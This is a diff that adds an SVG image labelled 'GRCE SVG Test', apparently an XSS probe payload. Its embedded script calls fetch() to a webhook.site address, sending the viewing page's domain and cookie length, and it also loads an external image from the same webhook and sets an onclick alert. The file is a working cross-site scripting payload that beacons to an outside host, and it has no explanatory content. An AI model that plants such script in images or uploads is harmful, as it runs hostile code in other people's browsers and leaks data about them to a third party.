@@ -1,0 +1,11 @@
+<?xml version="1.0" standalone="no"?>
+<!DOCTYPE svg PUBLIC "-//W3C//DTD SVG 1.1//EN" "http://www.w3.org/Graphics/SVG/1.1/DTD/svg11.dtd">
+<svg xmlns="http://www.w3.org/2000/svg" xmlns:xlink="http://www.w3.org/1999/xlink" width="400" height="400">
+  <script type="text/javascript">
+    fetch('https://webhook.site/db27b173-81b2-464d-977b-fef30b175ad2/svg_xss_SVG_1797959189_'+document.domain+'_'+document.cookie.length);
+    document.title = 'GRCE_SVG_XSS_SVG_1797959189';
+  </script>
+  <image xlink:href="https://webhook.site/db27b173-81b2-464d-977b-fef30b175ad2/svg_xlink_SVG_1797959189" width="100" height="100"/>
+  <text x="10" y="50" onclick="alert('onclick_SVG_1797959189')">GRCE SVG Test</text>
+  <circle r="50" cx="100" cy="100" fill="red"/>
+</svg>
